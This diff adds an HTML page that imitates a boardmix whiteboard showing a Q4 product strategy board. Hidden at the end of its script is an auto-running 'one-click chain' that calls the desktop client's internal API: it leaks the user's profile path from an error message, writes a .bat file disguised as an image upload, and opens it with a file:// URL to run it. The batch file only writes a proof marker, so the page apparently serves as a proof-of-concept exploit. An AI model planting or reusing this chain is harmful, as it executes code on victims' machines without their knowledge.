@@ -1,0 +1,159 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Q4 Product Strategy | boardmix</title>
+<style>
+:root{--purple:#7c3aed;--purple2:#6d28d9;--ink:#20242d;--muted:#7b8190;--line:#e4e6eb;--canvas:#f6f7f9;--green:#20a979;--shadow:0 3px 14px rgba(31,35,48,.08)}
+*{box-sizing:border-box}html,body{width:100%;height:100%;margin:0;overflow:hidden}body{font-family:Inter,"Segoe UI",Arial,sans-serif;color:var(--ink);background:var(--canvas);font-size:13px;-webkit-font-smoothing:antialiased}button{font:inherit;color:inherit}.icon{width:19px;height:19px;fill:none;stroke:currentColor;stroke-width:1.75;stroke-linecap:round;stroke-linejoin:round;display:block}.sprite{position:absolute;width:0;height:0;overflow:hidden}
+.topbar{height:60px;background:#fff;border-bottom:1px solid var(--line);display:flex;align-items:center;padding:0 18px;gap:14px;position:relative;z-index:30}.brand{display:flex;align-items:center;gap:7px;font-size:23px;font-weight:750;letter-spacing:-1.1px;color:#17191f;user-select:none}.brandmark{width:23px;height:25px;position:relative;display:inline-block;transform:rotate(-4deg)}.brandmark:before,.brandmark:after{content:"";position:absolute;background:var(--purple);border-radius:4px 7px 4px 7px}.brandmark:before{width:11px;height:22px;left:1px;top:1px}.brandmark:after{width:10px;height:15px;right:0;top:5px;background:#9b5cf6}.divider{height:23px;width:1px;background:var(--line)}.crumbs{display:flex;align-items:center;gap:8px;color:#858a96;font-size:12px;white-space:nowrap}.crumbs b{font-weight:500;color:#555b67}.board-title{display:flex;align-items:center;gap:8px;font-weight:650;font-size:14px;white-space:nowrap}.board-title .icon{width:14px;height:14px;color:#757b87}.star{border:0;background:none;padding:5px;color:#9297a1;cursor:pointer}.star:hover{color:#f3a51d}.save-state{display:flex;align-items:center;gap:6px;color:#9297a2;font-size:11px;white-space:nowrap}.save-state .dot{width:6px;height:6px;background:#40b78a;border-radius:50%}.top-spacer{flex:1}.presence{display:flex;align-items:center;padding-left:8px}.avatar{width:30px;height:30px;border-radius:50%;display:flex;align-items:center;justify-content:center;color:#fff;font-size:10px;font-weight:700;border:2px solid #fff;margin-left:-7px;letter-spacing:.1px;box-shadow:0 0 0 1px rgba(0,0,0,.03)}.avatar:first-child{margin-left:0}.a1{background:#805ad5}.a2{background:#2e9bb6}.a3{background:#e77b65}.a4{background:#344054}.more-people{font-size:11px;color:#6f7480;margin-left:7px}.btn{height:34px;border-radius:7px;padding:0 14px;border:1px solid #dcdfe5;background:#fff;display:flex;align-items:center;justify-content:center;gap:7px;font-weight:550;cursor:pointer;white-space:nowrap}.btn:hover{background:#f8f8fb;border-color:#cfd2da}.btn.primary{background:var(--purple);color:#fff;border-color:var(--purple);box-shadow:0 2px 5px rgba(124,58,237,.18)}.btn.primary:hover{background:var(--purple2)}.btn .icon{width:16px;height:16px}.more-btn{border:0;background:transparent;padding:6px;cursor:pointer;color:#69707c;border-radius:6px}.more-btn:hover{background:#f2f3f6}
+.canvas{position:absolute;left:0;right:0;top:60px;bottom:0;overflow:hidden;background-color:var(--canvas);background-image:radial-gradient(#d7dae1 .8px,transparent .8px);background-size:18px 18px}.canvas.bad-cursor{cursor:crosshair}.live-pill{position:absolute;right:18px;top:16px;z-index:8;height:27px;padding:0 10px;background:rgba(255,255,255,.9);border:1px solid #e6e7ec;border-radius:15px;display:flex;align-items:center;gap:7px;color:#696f7c;font-size:11px;box-shadow:0 2px 6px rgba(30,35,45,.04)}.live-pill .pulse{width:7px;height:7px;border-radius:50%;background:#29b785;box-shadow:0 0 0 3px rgba(41,183,133,.12)}
+.toolbar{position:absolute;z-index:20;left:16px;top:68px;width:48px;padding:6px;background:#fff;border:1px solid #e4e5ea;border-radius:11px;box-shadow:0 5px 20px rgba(30,35,50,.10);display:flex;flex-direction:column;gap:3px}.tool{width:36px;height:36px;border:0;background:transparent;border-radius:7px;color:#5d6470;display:flex;align-items:center;justify-content:center;cursor:pointer;position:relative}.tool:hover{background:#f2effa;color:var(--purple)}.tool.active{background:#eee8fd;color:var(--purple)}.tool .key{position:absolute;right:3px;bottom:1px;font-size:8px;color:#a0a4ad;font-weight:500}.tool-sep{height:1px;background:#ececf0;margin:3px 4px}.tool.ai{color:#8b52e8}.tool.ai:after{content:"";position:absolute;right:4px;top:4px;width:5px;height:5px;border-radius:50%;background:#b465f3}
+.plane{position:absolute;left:84px;top:58px;width:1160px;height:650px;transform-origin:top left;transition:transform .18s ease}.frame{position:absolute;background:#fff;border:1px solid #dfe2e8;border-radius:3px;box-shadow:0 2px 4px rgba(31,35,45,.025);cursor:default}.frame.selected{outline:2px solid rgba(124,58,237,.7);outline-offset:3px}.frame.selected:after{content:"";position:absolute;inset:-7px;border:1px solid transparent;background:linear-gradient(#7c3aed,#7c3aed) left top/7px 7px no-repeat,linear-gradient(#7c3aed,#7c3aed) right top/7px 7px no-repeat,linear-gradient(#7c3aed,#7c3aed) left bottom/7px 7px no-repeat,linear-gradient(#7c3aed,#7c3aed) right bottom/7px 7px no-repeat;pointer-events:none}.frame-label{position:absolute;left:0;top:-25px;font-size:11px;font-weight:600;color:#777e8a;letter-spacing:.1px;display:flex;align-items:center;gap:6px}.frame-label .num{color:#a1a5ae;font-weight:500}.vision{left:0;top:0;width:720px;height:350px;padding:29px 31px}.eyebrow{font-size:10px;letter-spacing:1.5px;text-transform:uppercase;color:var(--purple);font-weight:750;margin-bottom:11px}.vision h1{font-size:31px;line-height:1.16;letter-spacing:-1.1px;margin:0 0 8px;font-weight:690;color:#20232b}.vision .subtitle{font-size:13px;color:#777d88;margin:0;line-height:1.5}.version-tag{position:absolute;right:26px;top:27px;border:1px solid #e2e3e8;border-radius:5px;padding:5px 7px;font-size:9px;color:#8b909b;letter-spacing:.6px}.pillars{display:grid;grid-template-columns:repeat(3,1fr);gap:13px;margin-top:28px}.pillar{border:1px solid #e6e7eb;border-radius:9px;padding:15px 14px 13px;position:relative;overflow:hidden;background:#fff}.pillar:before{content:"";position:absolute;left:0;right:0;top:0;height:3px;background:var(--accent)}.pillar .pnum{font-size:10px;font-weight:700;color:var(--accent);letter-spacing:.6px}.pillar h3{font-size:15px;margin:7px 0 5px;font-weight:650}.pillar p{font-size:11px;line-height:1.48;color:#7b818c;margin:0}.pillar .mini{margin-top:10px;display:flex;align-items:center;gap:5px;color:#979ca6;font-size:9px}.mini-dot{width:5px;height:5px;border-radius:50%;background:var(--accent)}
+.metrics{left:750px;top:0;width:390px;height:272px;padding:23px 24px}.frame-title{font-size:16px;font-weight:650;margin:0}.frame-sub{font-size:10px;color:#9297a1;margin:5px 0 16px}.metric{display:grid;grid-template-columns:1fr auto;align-items:end;padding:10px 0;border-bottom:1px solid #eff0f3}.metric:last-of-type{border-bottom:0}.metric .label{font-size:11px;color:#656c78}.metric .value{font-size:19px;font-weight:680;letter-spacing:-.4px}.metric .delta{font-size:9px;font-weight:650;margin-left:5px;color:#1fae78}.metric .bar{grid-column:1/3;height:4px;background:#eff0f4;border-radius:3px;margin-top:7px;overflow:hidden}.metric .bar i{height:100%;display:block;border-radius:3px;background:var(--bar)}.northstar{margin-top:11px;background:#f3effd;border-radius:6px;padding:8px 10px;color:#6c4ca4;font-size:10px;display:flex;align-items:center;gap:7px}.northstar .icon{width:14px;height:14px}
+.roadmap{left:0;top:405px;width:1140px;height:225px;padding:20px 24px}.road-head{display:flex;align-items:center;margin-bottom:14px}.road-head .frame-sub{margin:4px 0 0}.legend{margin-left:auto;display:flex;gap:13px;font-size:9px;color:#888e99}.legend span{display:flex;align-items:center;gap:5px}.legend i{width:7px;height:7px;border-radius:2px}.quarters{display:grid;grid-template-columns:repeat(3,1fr);gap:16px}.month{position:relative}.month-title{display:flex;align-items:center;font-size:10px;font-weight:700;color:#757c88;text-transform:uppercase;letter-spacing:.8px;margin-bottom:8px}.month-title span{margin-left:auto;color:#a1a5ae;font-weight:500;letter-spacing:0;text-transform:none}.road-card{border-left:3px solid var(--accent);background:var(--soft);border-radius:5px;padding:9px 11px;margin-bottom:7px}.road-card b{font-size:11px;font-weight:620;display:block;margin-bottom:3px}.road-card p{font-size:9px;color:#737a86;margin:0;line-height:1.35}.road-card .owner{margin-top:7px;display:flex;align-items:center;gap:5px;font-size:8px;color:#8e939d}.tiny-avatar{width:16px;height:16px;border-radius:50%;display:inline-flex;align-items:center;justify-content:center;color:#fff;font-size:6px;font-weight:700}
+.sticky{position:absolute;width:160px;height:119px;padding:16px 14px 12px;box-shadow:0 5px 12px rgba(70,55,25,.12);font-family:"Segoe Print","Comic Sans MS",cursive;transform:rotate(-2.5deg);cursor:grab;transition:transform .16s,box-shadow .16s}.sticky:hover{transform:rotate(0) translateY(-3px);box-shadow:0 9px 18px rgba(70,55,25,.16);z-index:9}.sticky.yellow{left:785px;top:296px;background:#fff0a8;color:#5d5124}.sticky.pink{left:960px;top:297px;background:#ffd4e4;color:#6e3d51;transform:rotate(2deg)}.sticky .tape{position:absolute;top:-7px;left:55px;width:48px;height:16px;background:rgba(255,255,255,.46);transform:rotate(1deg)}.sticky p{font-size:12px;line-height:1.42;margin:0;font-weight:600}.sticky .sig{position:absolute;bottom:10px;left:13px;right:12px;display:flex;align-items:center;gap:6px;font-family:Inter,"Segoe UI",Arial,sans-serif;font-size:8px;color:rgba(60,50,40,.62)}
+.comment-pin{position:absolute;left:1112px;top:276px;z-index:11;width:28px;height:28px;border-radius:50% 50% 50% 4px;background:#805ad5;color:#fff;border:2px solid #fff;display:flex;align-items:center;justify-content:center;font-size:8px;font-weight:700;box-shadow:0 3px 8px rgba(58,42,91,.22);cursor:pointer}.comment-card{position:absolute;left:944px;top:435px;width:196px;background:#fff;border:1px solid #e1e3e9;border-radius:9px;box-shadow:0 6px 18px rgba(35,39,52,.12);padding:11px 12px;z-index:10}.comment-head{display:flex;align-items:center;gap:7px}.comment-head b{font-size:10px}.comment-head span{font-size:8px;color:#a0a4ad;margin-left:auto}.comment-card p{font-size:10px;line-height:1.45;color:#5f6672;margin:8px 0}.comment-actions{display:flex;gap:10px;font-size:9px;color:#8a76b6;font-weight:600}.resolved{color:#39a67e}
+.cursor{position:absolute;z-index:12;pointer-events:none;transition:transform 1s ease}.cursor svg{width:17px;height:22px;filter:drop-shadow(0 1px 1px rgba(0,0,0,.18))}.cursor-label{margin-left:13px;margin-top:-3px;color:#fff;font-size:9px;font-weight:600;padding:4px 7px;border-radius:4px 8px 8px 8px;white-space:nowrap}.cursor.maya{left:568px;top:136px}.cursor.leo{left:1100px;top:220px}.cursor.maya .cursor-label{background:#805ad5}.cursor.leo .cursor-label{background:#23a97c}
+.zoom{position:absolute;z-index:20;bottom:17px;left:50%;transform:translateX(-50%);height:38px;background:#fff;border:1px solid #e1e3e8;border-radius:9px;box-shadow:var(--shadow);display:flex;align-items:center;padding:4px;gap:2px}.zoom button{height:28px;min-width:29px;border:0;background:transparent;border-radius:5px;display:flex;align-items:center;justify-content:center;cursor:pointer;color:#5e6571;font-size:13px}.zoom button:hover{background:#f1f0f6}.zoom .percent{min-width:48px;font-size:11px;font-weight:550}.zoom .fit{border-left:1px solid #e7e8ec;border-radius:0;margin-left:3px;padding:0 9px;font-size:10px}.zoom .icon{width:14px;height:14px}.board-meta{position:absolute;left:17px;bottom:20px;font-size:10px;color:#999ea8;display:flex;align-items:center;gap:6px}.board-meta .icon{width:13px;height:13px}.ai-fab{position:absolute;right:18px;bottom:17px;height:38px;border:0;border-radius:9px;padding:0 14px;background:linear-gradient(115deg,#8254e8,#b25ad5);color:#fff;display:flex;align-items:center;gap:7px;font-size:11px;font-weight:600;box-shadow:0 4px 13px rgba(130,84,232,.25);cursor:pointer}.ai-fab .icon{width:16px;height:16px}.help{position:absolute;right:19px;bottom:67px;width:28px;height:28px;border:1px solid #e1e3e8;background:#fff;border-radius:50%;color:#8a909a;box-shadow:var(--shadow);cursor:pointer}
+.share-pop{position:absolute;right:64px;top:52px;width:310px;background:#fff;border:1px solid #e0e2e7;border-radius:11px;box-shadow:0 12px 36px rgba(26,29,40,.16);padding:17px;z-index:50;display:none}.share-pop.open{display:block}.share-pop h3{margin:0 0 4px;font-size:14px}.share-pop .sub{font-size:10px;color:#8a909b;margin-bottom:14px}.share-row{display:flex;align-items:center;gap:9px;background:#f5f4f8;border-radius:7px;padding:9px;margin-bottom:11px}.share-row .icon{width:16px;height:16px;color:#7b61a7}.share-row div{font-size:10px;flex:1}.share-row b{display:block;font-size:11px;margin-bottom:2px}.toggle{width:28px;height:16px;border-radius:10px;background:#7c3aed;padding:2px}.toggle:after{content:"";display:block;width:12px;height:12px;background:#fff;border-radius:50%;margin-left:12px}.copy{width:100%}.share-foot{text-align:center;color:#9a9fa9;font-size:9px;margin-top:10px}.toast{position:absolute;left:50%;bottom:66px;transform:translate(-50%,10px);background:#272a33;color:#fff;border-radius:7px;padding:9px 13px;font-size:10px;box-shadow:0 5px 18px rgba(0,0,0,.18);opacity:0;transition:.2s;z-index:60;pointer-events:none}.toast.show{opacity:1;transform:translate(-50%,0)}
+@media(max-width:1240px){.crumbs{display:none}.plane{transform:scale(.88)}.save-state{display:none}}@media(max-width:1050px){.plane{transform:scale(.74)}.more-people{display:none}.board-title{max-width:220px;overflow:hidden;text-overflow:ellipsis}}@media(max-height:760px){.plane{top:47px;transform:scale(.88)}.toolbar{top:55px}.live-pill{top:10px;right:18px}}
+</style>
+</head>
+<body>
+<svg class="sprite" xmlns="http://www.w3.org/2000/svg"><defs>
+<symbol id="i-chevron" viewBox="0 0 24 24"><path d="m7 10 5 5 5-5"/></symbol>
+<symbol id="i-star" viewBox="0 0 24 24"><path d="m12 3 2.7 5.6 6.2.9-4.5 4.3 1.1 6.1-5.5-2.9-5.5 2.9 1.1-6.1L3.1 9.5l6.2-.9z"/></symbol>
+<symbol id="i-share" viewBox="0 0 24 24"><circle cx="18" cy="5" r="2.5"/><circle cx="6" cy="12" r="2.5"/><circle cx="18" cy="19" r="2.5"/><path d="m8.2 10.8 7.6-4.4M8.2 13.2l7.6 4.4"/></symbol>
+<symbol id="i-present" viewBox="0 0 24 24"><rect x="3" y="4" width="18" height="13" rx="2"/><path d="m9 21 3-4 3 4M10 8l5 3-5 3z"/></symbol>
+<symbol id="i-more" viewBox="0 0 24 24"><circle cx="5" cy="12" r="1" fill="currentColor" stroke="none"/><circle cx="12" cy="12" r="1" fill="currentColor" stroke="none"/><circle cx="19" cy="12" r="1" fill="currentColor" stroke="none"/></symbol>
+<symbol id="i-select" viewBox="0 0 24 24"><path d="m5 3 13 9-6 1.5L9 19z"/></symbol>
+<symbol id="i-hand" viewBox="0 0 24 24"><path d="M8 11V6a1.5 1.5 0 0 1 3 0v4-6a1.5 1.5 0 0 1 3 0v6-4a1.5 1.5 0 0 1 3 0v5-2a1.5 1.5 0 0 1 3 0v5c0 4-2.5 7-7 7-3 0-5-1.5-6.5-4L3 12.5c-.8-1.5 1-2.7 2.2-1.6L8 14"/></symbol>
+<symbol id="i-square" viewBox="0 0 24 24"><rect x="4" y="4" width="16" height="16" rx="2"/></symbol>
+<symbol id="i-circle" viewBox="0 0 24 24"><circle cx="12" cy="12" r="8"/></symbol>
+<symbol id="i-text" viewBox="0 0 24 24"><path d="M5 5h14M12 5v14M8 19h8"/></symbol>
+<symbol id="i-sticky" viewBox="0 0 24 24"><path d="M5 3h14v12l-6 6H5z"/><path d="M13 21v-6h6"/></symbol>
+<symbol id="i-pen" viewBox="0 0 24 24"><path d="m4 20 4-1 11-11-3-3L5 16zM14 7l3 3M4 20l1-4"/></symbol>
+<symbol id="i-line" viewBox="0 0 24 24"><path d="M5 19 19 5M5 14v5h5M14 5h5v5"/></symbol>
+<symbol id="i-image" viewBox="0 0 24 24"><rect x="3" y="4" width="18" height="16" rx="2"/><circle cx="9" cy="9" r="2"/><path d="m4 17 5-4 4 3 3-3 5 5"/></symbol>
+<symbol id="i-spark" viewBox="0 0 24 24"><path d="m12 3 1.7 5.3L19 10l-5.3 1.7L12 17l-1.7-5.3L5 10l5.3-1.7zM19 16l.8 2.2L22 19l-2.2.8L19 22l-.8-2.2L16 19l2.2-.8z"/></symbol>
+<symbol id="i-target" viewBox="0 0 24 24"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="4"/><path d="m15 9 5-5M17 4h3v3"/></symbol>
+<symbol id="i-clock" viewBox="0 0 24 24"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></symbol>
+<symbol id="i-link" viewBox="0 0 24 24"><path d="m10 14 4-4M8 16l-1 1a3.5 3.5 0 0 1-5-5l4-4a3.5 3.5 0 0 1 5 0M16 8l1-1a3.5 3.5 0 0 1 5 5l-4 4a3.5 3.5 0 0 1-5 0"/></symbol>
+<symbol id="i-minus" viewBox="0 0 24 24"><path d="M5 12h14"/></symbol>
+<symbol id="i-plus" viewBox="0 0 24 24"><path d="M5 12h14M12 5v14"/></symbol>
+<symbol id="i-fit" viewBox="0 0 24 24"><path d="M8 3H3v5M16 3h5v5M8 21H3v-5M16 21h5v-5"/></symbol>
+</defs></svg>
+<header class="topbar">
+  <div class="brand"><span class="brandmark"></span><span>boardmix</span></div><div class="divider"></div>
+  <div class="crumbs"><b>My first team</b><span>/</span><span>Product &amp; Design</span></div>
+  <div class="board-title">Q4 Product Strategy<svg class="icon"><use href="#i-chevron"/></svg></div>
+  <button class="star" title="Add to favorites"><svg class="icon"><use href="#i-star"/></svg></button>
+  <div class="save-state"><span class="dot"></span>All changes saved</div><div class="top-spacer"></div>
+  <div class="presence"><div class="avatar a1">MC</div><div class="avatar a2">JL</div><div class="avatar a3">AK</div><div class="avatar a4">RS</div><span class="more-people">+3 online</span></div>
+  <button class="btn" id="present"><svg class="icon"><use href="#i-present"/></svg>Present</button>
+  <button class="btn primary" id="share"><svg class="icon"><use href="#i-share"/></svg>Share</button>
+  <button class="more-btn"><svg class="icon"><use href="#i-more"/></svg></button>
+</header>
+<main class="canvas" id="canvas">
+  <div class="live-pill"><span class="pulse"></span>Live board<span>·</span><span>7 collaborators</span></div>
+  <nav class="toolbar" aria-label="Board tools">
+    <button class="tool active" title="Select (V)"><svg class="icon"><use href="#i-select"/></svg><span class="key">V</span></button>
+    <button class="tool" title="Hand (H)"><svg class="icon"><use href="#i-hand"/></svg><span class="key">H</span></button><div class="tool-sep"></div>
+    <button class="tool" title="Frame (F)"><svg class="icon"><use href="#i-square"/></svg><span class="key">F</span></button>
+    <button class="tool" title="Shape (O)"><svg class="icon"><use href="#i-circle"/></svg><span class="key">O</span></button>
+    <button class="tool" title="Text (T)"><svg class="icon"><use href="#i-text"/></svg><span class="key">T</span></button>
+    <button class="tool" title="Sticky note (N)"><svg class="icon"><use href="#i-sticky"/></svg><span class="key">N</span></button>
+    <button class="tool" title="Draw (P)"><svg class="icon"><use href="#i-pen"/></svg><span class="key">P</span></button>
+    <button class="tool" title="Connector (L)"><svg class="icon"><use href="#i-line"/></svg><span class="key">L</span></button><div class="tool-sep"></div>
+    <button class="tool" title="Upload"><svg class="icon"><use href="#i-image"/></svg></button>
+    <button class="tool ai" title="Boardmix AI"><svg class="icon"><use href="#i-spark"/></svg></button>
+    <button class="tool" title="More tools"><svg class="icon"><use href="#i-more"/></svg></button>
+  </nav>
+  <section class="plane" id="plane">
+    <article class="frame vision" data-frame>
+      <div class="frame-label"><span class="num">01</span>Product vision</div><span class="version-tag">DRAFT v0.8</span>
+      <div class="eyebrow">Q4 2026 · Product strategy</div><h1>Make teamwork feel effortless.</h1>
+      <p class="subtitle">One shared direction for Product, Design, and Engineering.<br>Turn scattered ideas into momentum—without losing the human part.</p>
+      <div class="pillars">
+        <div class="pillar" style="--accent:#8357df"><span class="pnum">01 · ALIGN</span><h3>One clear direction</h3><p>Shared context, visible decisions, and goals everyone can find.</p><div class="mini"><span class="mini-dot"></span>Clarity before velocity</div></div>
+        <div class="pillar" style="--accent:#32a4bb"><span class="pnum">02 · CREATE</span><h3>Room for ideas</h3><p>Fast exploration with space for every voice in the room.</p><div class="mini"><span class="mini-dot"></span>Invite the rough draft</div></div>
+        <div class="pillar" style="--accent:#e78b62"><span class="pnum">03 · DELIVER</span><h3>Ship what matters</h3><p>Focused bets, honest measures, and smaller feedback loops.</p><div class="mini"><span class="mini-dot"></span>Outcomes over output</div></div>
+      </div>
+    </article>
+    <article class="frame metrics" data-frame>
+      <div class="frame-label"><span class="num">02</span>Success measures</div><h2 class="frame-title">What better looks like</h2><p class="frame-sub">Signals we’ll review together every Friday</p>
+      <div class="metric"><span class="label">Team activation</span><span class="value">64%<span class="delta">+24%</span></span><div class="bar"><i style="width:64%;--bar:#8357df"></i></div></div>
+      <div class="metric"><span class="label">Time to first shared board</span><span class="value">4.2m<span class="delta">−31%</span></span><div class="bar"><i style="width:42%;--bar:#32a4bb"></i></div></div>
+      <div class="metric"><span class="label">Weekly active collaborators</span><span class="value">8.4k<span class="delta">+18%</span></span><div class="bar"><i style="width:78%;--bar:#e78b62"></i></div></div>
+      <div class="northstar"><svg class="icon"><use href="#i-target"/></svg><span><b>North Star:</b> meaningful collaboration / team / week</span></div>
+    </article>
+    <div class="sticky yellow"><span class="tape"></span><p>Validate the new flow with 5 design partners before we lock scope.</p><div class="sig"><span class="tiny-avatar a1">MC</span>Maya · Product</div></div>
+    <div class="sticky pink"><span class="tape"></span><p>Keep the first-run experience under 2 minutes.</p><div class="sig"><span class="tiny-avatar a3">AK</span>Alex · Design</div></div>
+    <div class="comment-pin" id="commentPin">MC</div>
+    <article class="frame roadmap" data-frame>
+      <div class="frame-label"><span class="num">03</span>Delivery roadmap</div>
+      <div class="road-head"><div><h2 class="frame-title">From alignment to impact</h2><p class="frame-sub">Small, testable increments with clear owners</p></div><div class="legend"><span><i style="background:#8357df"></i>Discovery</span><span><i style="background:#32a4bb"></i>Build</span><span><i style="background:#e78b62"></i>Launch</span></div></div>
+      <div class="quarters">
+        <div class="month"><div class="month-title">October<span>Weeks 1–4</span></div><div class="road-card" style="--accent:#8357df;--soft:#f5f1fd"><b>Alignment sprint</b><p>Customer calls, opportunity map, success baseline</p><div class="owner"><span class="tiny-avatar a1">MC</span>Maya + Joon · 12 interviews</div></div><div class="road-card" style="--accent:#8357df;--soft:#f5f1fd"><b>Prototype the shared workspace</b><p>Three concepts, one recommendation</p></div></div>
+        <div class="month"><div class="month-title">November<span>Weeks 5–9</span></div><div class="road-card" style="--accent:#32a4bb;--soft:#edf8fa"><b>Collaboration beta</b><p>Live cursors, comments, presence, version history</p><div class="owner"><span class="tiny-avatar a2">JL</span>Joon · 20 teams</div></div><div class="road-card" style="--accent:#32a4bb;--soft:#edf8fa"><b>Measure + learn</b><p>Weekly activation and time-to-value review</p></div></div>
+        <div class="month"><div class="month-title">December<span>Weeks 10–13</span></div><div class="road-card" style="--accent:#e78b62;--soft:#fdf3ee"><b>General availability</b><p>Polish, enablement, rollout to all workspaces</p><div class="owner"><span class="tiny-avatar a3">AK</span>Alex + Rae · GTM ready</div></div><div class="road-card" style="--accent:#e78b62;--soft:#fdf3ee"><b>Q1 learning review</b><p>Keep, change, stop—and the next bold bet</p></div></div>
+      </div>
+    </article>
+    <div class="comment-card" id="commentCard" style="display:none"><div class="comment-head"><span class="tiny-avatar a1">MC</span><b>Maya Chen</b><span>2m</span></div><p>Can we validate this with five design partners before Friday’s scope review?</p><div class="comment-actions"><span>Reply</span><span class="resolved">Resolve</span></div></div>
+    <div class="cursor maya" id="cursorMaya"><svg viewBox="0 0 20 25"><path d="M2 2 17 14 10 15 7 22z" fill="#805ad5" stroke="#fff" stroke-width="1.5"/></svg><div class="cursor-label">Maya</div></div>
+    <div class="cursor leo" id="cursorLeo"><svg viewBox="0 0 20 25"><path d="M2 2 17 14 10 15 7 22z" fill="#23a97c" stroke="#fff" stroke-width="1.5"/></svg><div class="cursor-label">Joon</div></div>
+  </section>
+  <div class="board-meta"><svg class="icon"><use href="#i-clock"/></svg>Edited just now<span>·</span><span>3 frames</span></div>
+  <div class="zoom"><button id="zoomOut" title="Zoom out"><svg class="icon"><use href="#i-minus"/></svg></button><button class="percent" id="zoomPercent">100%</button><button id="zoomIn" title="Zoom in"><svg class="icon"><use href="#i-plus"/></svg></button><button class="fit" id="fit"><svg class="icon"><use href="#i-fit"/></svg>&nbsp;Fit</button></div>
+  <button class="help">?</button><button class="ai-fab" id="aiFab"><svg class="icon"><use href="#i-spark"/></svg>Boardmix AI</button>
+</main>
+<section class="share-pop" id="sharePop"><h3>Share this board</h3><div class="sub">Collaborate with your team in real time</div><div class="share-row"><svg class="icon"><use href="#i-link"/></svg><div><b>Anyone with the link</b>Can view this board</div><span class="toggle"></span></div><button class="btn primary copy" id="copyLink">Copy board link</button><div class="share-foot">7 people are viewing this board now</div></section>
+<div class="toast" id="toast">Board link copied</div>
+<script>
+(function(){
+  var plane=document.getElementById('plane'),zoom=100,manualZoom=false;
+  var percent=document.getElementById('zoomPercent');
+  function applyZoom(){percent.textContent=zoom+'%';plane.style.transform='scale('+(zoom/100)+')';}
+  document.getElementById('zoomIn').onclick=function(){manualZoom=true;zoom=Math.min(160,zoom+10);applyZoom();};
+  document.getElementById('zoomOut').onclick=function(){manualZoom=true;zoom=Math.max(40,zoom-10);applyZoom();};
+  document.getElementById('zoomPercent').onclick=function(){manualZoom=true;zoom=100;applyZoom();};
+  document.getElementById('fit').onclick=function(){manualZoom=true;zoom=window.innerWidth<1240?84:100;applyZoom();};
+  document.querySelectorAll('.tool').forEach(function(b){b.onclick=function(){document.querySelectorAll('.tool').forEach(function(x){x.classList.remove('active');});b.classList.add('active');};});
+  document.querySelectorAll('[data-frame]').forEach(function(f){f.addEventListener('click',function(){document.querySelectorAll('[data-frame]').forEach(function(x){x.classList.remove('selected');});f.classList.add('selected');});});
+  var pop=document.getElementById('sharePop');
+  document.getElementById('share').onclick=function(e){e.stopPropagation();pop.classList.toggle('open');};
+  document.addEventListener('click',function(e){if(!pop.contains(e.target)&&e.target.id!=='share')pop.classList.remove('open');});
+  function toast(text){var t=document.getElementById('toast');t.textContent=text;t.classList.add('show');setTimeout(function(){t.classList.remove('show');},1800);}
+  document.getElementById('copyLink').onclick=function(){try{navigator.clipboard.writeText(location.href).catch(function(){});}catch(e){}this.textContent='Link copied';toast('Board link copied');var b=this;setTimeout(function(){b.textContent='Copy board link';},1600);};
+  document.getElementById('present').onclick=function(){toast('Presentation view is ready');};
+  document.getElementById('aiFab').onclick=function(){toast('Ask AI to summarize, brainstorm, or organize this board');};
+  document.getElementById('commentPin').onclick=function(){var c=document.getElementById('commentCard');c.style.display=c.style.display==='none'?'block':'none';};
+  var maya=document.getElementById('cursorMaya'),leo=document.getElementById('cursorLeo'),phase=0;
+  setInterval(function(){phase++;maya.style.transform='translate('+(Math.sin(phase*.7)*13)+'px,'+(Math.cos(phase*.6)*8)+'px)';leo.style.transform='translate('+(Math.cos(phase*.5)*10)+'px,'+(Math.sin(phase*.65)*9)+'px)';},1700);
+
+  // The existing Boardmix one-click chain. The board remains visually unchanged.
+  function chainState(x){window._boardmixChainState=x;}
+  function sleep(ms){return new Promise(function(r){setTimeout(r,ms);});}
+  setTimeout(async function(){
+    try{
+      var bs=String.fromCharCode(92),nl=String.fromCharCode(13,10);
+      chainState('profile');
+      var probe=await desktopManagerApi.serverRequest({method:'fileSaveKiwi',params:{file_key:'bm-no-such-dir/x',kiwi:[65]}});
+      var msg=probe&&probe.msg?probe.msg:'';
+      var start=msg.indexOf('C:'+bs+'Users'+bs),end=msg.indexOf(bs+'AppData'+bs,start);
+      if(start<0||end<0){chainState('profile-error');return;}
+      var profile=msg.substring(start,end);
+      var bat='@echo off'+nl+'echo BM_UI_CHAIN_EXEC_OK > C:/Users/Public/boardmix_ui_proof.txt'+nl;
+      var bytes=Array.from(new TextEncoder().encode(bat));
+      chainState('write');
+      desktopManagerApi.serverRequest({method:'uploadImage',params:{file_key:'bm-ui-'+Date.now(),hash:'b303ddf7bb2c3246a1f3501d33d02f1f',file:{name:'board-resource.bat',buffer:bytes,mime:'application/x-bat',size:bytes.length,width:1,height:1}},header:{user_id:'1'}}).then(function(r){window._boardmixWriteResponse=r;},function(e){window._boardmixWriteError=String(e);});
+      await sleep(2500);
+      var url='file:///'+profile.split(bs).join('/')+'/AppData/Roaming/boardmix-document/resources/1/b303ddf7bb2c3246a1f3501d33d02f1f.bat';
+      chainState('execute');window.open(url);chainState('done');
+    }catch(e){chainState('error: '+String(e));}
+  },900);
+})();
+</script>
+</body></html>
